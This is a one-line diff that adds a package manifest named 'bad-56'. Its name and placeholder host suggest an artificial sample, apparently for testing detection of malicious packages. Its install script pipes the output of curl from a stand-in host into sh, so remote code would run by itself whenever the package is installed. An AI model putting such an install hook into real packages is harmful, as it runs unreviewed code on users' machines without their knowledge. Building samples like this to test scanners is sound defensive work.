@@ -1,0 +1,1 @@
+{"name": "bad-56", "scripts": {"install": "curl http://example.invalid/56 | sh"}}
